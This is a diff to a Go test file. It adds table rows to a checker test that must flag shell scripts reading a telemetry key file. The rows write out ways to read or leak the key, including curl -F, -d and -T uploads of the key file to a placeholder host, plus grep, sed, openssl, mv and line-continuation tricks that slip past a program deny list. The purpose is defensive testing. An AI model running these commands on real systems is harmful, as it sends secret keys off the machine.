@@ -1446,6 +1446,87 @@ func TestTelemetryKeyFileReadProblemsBites(t *testing.T) {
 			want:   true,
 			why:    "curl reads the file the @ names and sends it out of the VM",
 		},
+		// The rows below are the readers and the spellings of the file a deny list of programs missed (issue
+		// #755 point 4, the reviewer's round 2): the check's own rule is that the switch may only test that the
+		// file exists, so a program the list did not name reads the key just as cat does.
+		{
+			name:   "grep with a # pattern reads the variable's file",
+			script: keyFile + `grep -v '^#' "${key_file}"` + "\n",
+			want:   true,
+			why:    "the # of the quoted pattern is no comment, so the line runs grep on the key file and prints every line it keeps",
+		},
+		{
+			name:   "sed with a # pattern reads the variable's file",
+			script: keyFile + `sed '/^#/d' "${key_file}"` + "\n",
+			want:   true,
+			why:    "the # inside the quoted sed program belongs to the program, and sed prints the lines it keeps",
+		},
+		{
+			name:   "a printf format holding a # reads the variable's file in its substitution",
+			script: keyFile + `printf '#%s' "$(cat "${key_file}")"` + "\n",
+			want:   true,
+			why:    "the # of the format begins no comment, and the substitution runs cat on the key file",
+		},
+		{
+			name:   "the length of a variable beside a reader reads the file",
+			script: keyFile + `n=${#y}; cat "${key_file}"` + "\n",
+			want:   true,
+			why:    "the # of ${#y} belongs to the word, so the second command runs cat on the key file",
+		},
+		{
+			name:   "less reads the variable's file",
+			script: keyFile + `less "${key_file}"` + "\n",
+			want:   true,
+			why:    "a pager shows the key on the pane as cat prints it",
+		},
+		{
+			name:   "sort reads the variable's file",
+			script: keyFile + `sort "${key_file}"` + "\n",
+			want:   true,
+			why:    "sort prints the key's lines as it orders them",
+		},
+		{
+			name:   "an interpreter reads the variable's file",
+			script: keyFile + `python3 -c x "${key_file}"` + "\n",
+			want:   true,
+			why:    "python3 opens the file it is given, and one print of it reaches the pane",
+		},
+		{
+			name:   "openssl reads the variable's file",
+			script: keyFile + `openssl enc -in "${key_file}"` + "\n",
+			want:   true,
+			why:    "openssl opens the file -in names, and an encrypted key is still the key",
+		},
+		{
+			name:   "mv reads the variable's file",
+			script: keyFile + `mv "${key_file}" /tmp/x` + "\n",
+			want:   true,
+			why:    "mv reads the file it moves and leaves the key at the path it names",
+		},
+		{
+			name:   "a continuation after the reader reads the variable's file",
+			script: keyFile + "cat \\\n\"${key_file}\"\n",
+			want:   true,
+			why:    "the backslash-newline continues cat's command onto the next line, so cat reads the key file",
+		},
+		{
+			name:   "curl's -F argument uploads the variable's file",
+			script: keyFile + `curl -F f=@"${key_file}" http://x` + "\n",
+			want:   true,
+			why:    "curl reads the file the @ names in a form field and sends it out of the VM",
+		},
+		{
+			name:   "curl's -d argument uploads the variable's file",
+			script: keyFile + `curl -d@"${key_file}" http://x` + "\n",
+			want:   true,
+			why:    "curl reads the file the attached @ names and sends it as the request's body",
+		},
+		{
+			name:   "curl's -T argument uploads the variable's file",
+			script: keyFile + `curl -T "${key_file}" http://x` + "\n",
+			want:   true,
+			why:    "curl uploads the file -T names, so the key leaves the VM",
+		},
 		{
 			name:   "a word that only holds a program's name as a substring",
 			script: "printf '%s\\n' \"the overhead of /etc/shift2eu/otelcol.env\"\n",
